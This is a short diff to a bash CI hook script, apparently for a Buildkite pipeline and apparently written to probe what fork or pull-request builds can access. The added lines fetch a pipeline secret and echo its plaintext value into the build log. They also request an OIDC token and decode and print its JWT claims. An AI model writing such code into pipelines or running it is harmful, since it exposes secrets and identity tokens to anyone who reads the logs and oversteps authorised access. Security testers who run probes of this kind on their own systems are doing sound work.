@@ -1,3 +1,6 @@
 #!/bin/bash
-echo "ZZ_GHG_FORK_HOOK_RAN branch=${BUILDKITE_BRANCH:-} pr=${BUILDKITE_PULL_REQUEST:-} commit=${BUILDKITE_COMMIT:-}"
-env | grep -E '^BUILDKITE_(PULL_REQUEST|BRANCH|COMMIT|GITHUB|BUILD_CREATOR|BUILD_AUTHOR|SOURCE)' | sort
+echo "ZZ_GHG_HOOK branch=${BUILDKITE_BRANCH:-} pr=${BUILDKITE_PULL_REQUEST:-} commit=${BUILDKITE_COMMIT:-} prrepo=${BUILDKITE_PULL_REQUEST_REPO:-}"
+if V=$(buildkite-agent secret get ZZ_GHG_BRANCH_SECRET 2>/dev/null); then echo "SECRET_OK=$V"; else echo "SECRET_DENIED"; fi
+T=$(buildkite-agent oidc request-token --audience zz-ghg 2>/dev/null || true)
+echo "OIDC_LEN=${#T}"
+if [ -n "$T" ]; then echo "$T" | cut -d. -f2 | tr '_-' '/+' | awk '{l=length($0)%4; if(l==2) $0=$0"=="; else if(l==3) $0=$0"="; print}' | base64 -d 2>/dev/null | head -c 1000; echo; fi
